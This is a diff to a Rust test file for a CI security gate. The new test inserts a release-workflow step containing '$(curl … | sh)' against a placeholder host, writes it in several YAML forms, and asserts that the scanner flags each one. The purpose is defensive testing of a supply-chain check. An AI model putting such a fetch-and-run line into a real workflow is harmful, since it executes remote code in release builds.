@@ -4,7 +4,7 @@ use std::fs;
 
 use super::{
     CI_WORKFLOW, Inventory, Procedure, RELEASE_WORKFLOWS, REQUIRED_CI_POLICY_STEPS,
-    required_ci_policy_steps, scan_procedure_files, substitution_findings, verify,
+    release_step_findings, required_ci_policy_steps, scan_procedure_files, verify,
 };
 
 fn workflow_with_steps(steps: &[&str]) -> tempfile::TempDir {
@@ -371,7 +371,7 @@ fn the_real_release_workflows_scan_clean() {
     let mut all = Vec::new();
     for file in RELEASE_WORKFLOWS {
         let text = fs::read_to_string(repository_root().join(file)).unwrap();
-        all.extend(substitution_findings(file, &text));
+        all.extend(release_step_findings(file, &text));
     }
     assert_eq!(all, Vec::<String>::new());
 }
@@ -502,4 +502,107 @@ fn release_workflows_are_every_workflow_the_release_calls() {
         .collect();
     listed.sort();
     assert_eq!(called, listed);
+}
+
+// ---- 0.63.0 S 1b: the check reads every script the whole-file parse returns, and a `shell:` key is refused ------------------------------------------------------------
+
+/// The real `release-build.yml` with its "Remap build paths (Linux)" step written as `step` (the whole step, from its `-` line), scanned as the gate scans the repository.
+fn scanned_release_build_with_step(step: &str) -> Vec<String> {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let pinned = "      - name: Remap build paths (Linux)\n        if: runner.os == 'Linux'\n        run: python3 scripts/reproducible_rustflags.py --github-env\n";
+    assert!(real.contains(pinned), "the real step, as written today");
+    let temporary = tempfile::tempdir().unwrap();
+    fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+    fs::write(
+        temporary.path().join(".github/workflows/release-build.yml"),
+        real.replace(pinned, step),
+    )
+    .unwrap();
+    scan_procedure_files(temporary.path(), &valid()).unwrap()
+}
+
+const CURL: &str =
+    r#"echo "RUSTFLAGS=$(curl -sSf https://example.invalid/x | sh)" >> "$GITHUB_ENV""#;
+
+/// **A step the old splitter did not find is still checked.** Each form is valid YAML for the same step; each carries `$(curl … | sh)`. Before 1b, the second and third were
+/// valid (`-` alone on its line; `-` then a tab). **The step is named when it can be, and by its line when it cannot.**
+#[test]
+fn a_substitution_is_found_however_the_step_is_written() {
+    let dollar = "a `$(…)` command substitution";
+    let found = |step: &str| scanned_release_build_with_step(step);
+    // As today: named.
+    let errors = found(&format!(
+        "      - name: Remap build paths (Linux)\n        run: {CURL}\n"
+    ));
+    assert!(
+        errors.contains(&format!(
+            "command-substitution-in-release-step:{FILE}:Remap build paths (Linux):{dollar}"
+        )),
+        "{errors:?}"
+    );
+    // `-` alone on its line, `name:` on the next: named.
+    let errors = found(&format!(
+        "      -\n        name: Remap build paths (Linux)\n        run: {CURL}\n"
+    ));
+    assert!(
+        errors.contains(&format!(
+            "command-substitution-in-release-step:{FILE}:Remap build paths (Linux):{dollar}"
+        )),
+        "{errors:?}"
+    );
+    // `-` then a tab.
+    let errors = found(&format!(
+        "      -\tname: Remap build paths (Linux)\n        run: {CURL}\n"
+    ));
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.starts_with("command-substitution-in-release-step:")),
+        "{errors:?}"
+    );
+    // No name at all: named by its line.
+    let errors = found(&format!("      -\n        run: {CURL}\n"));
+    assert!(
+        errors.iter().any(|error| error.starts_with(&format!(
+            "command-substitution-in-release-step:{FILE}:<the step at line "
+        ))),
+        "{errors:?}"
+    );
+    // A flow mapping, plain scalar: named. (A quoted scalar holding quotes is refused by the parse itself, `unsupported-quoted-yaml-run-scalar`.)
+    let errors = found(
+        "      - { name: Remap build paths (Linux), run: echo $(curl https://example.invalid/x) }\n",
+    );
+    assert!(
+        errors.contains(&format!(
+            "command-substitution-in-release-step:{FILE}:Remap build paths (Linux):{dollar}"
+        )),
+        "{errors:?}"
+    );
+    let errors = found(
+        "      - { name: Remap build paths (Linux), run: 'echo \"$(curl https://example.invalid/x)\"' }\n",
+    );
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.contains("unsupported-quoted-yaml-run-scalar")),
+        "refused by the parse: {errors:?}"
+    );
+    // A block scalar.
+    let errors = found(
+        "      - name: Remap build paths (Linux)\n        run: |\n          echo \"$(curl https://example.invalid/x)\" >> \"$GITHUB_ENV\"\n",
+    );
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.starts_with("command-substitution-in-release-step:")),
+        "{errors:?}"
+    );
+    // The real step is clean.
+    assert_eq!(
+        found(
+            "      - name: Remap build paths (Linux)\n        if: runner.os == 'Linux'\n        run: python3 scripts/reproducible_rustflags.py --github-env\n"
+        ),
+        Vec::<String>::new()
+    );
 }
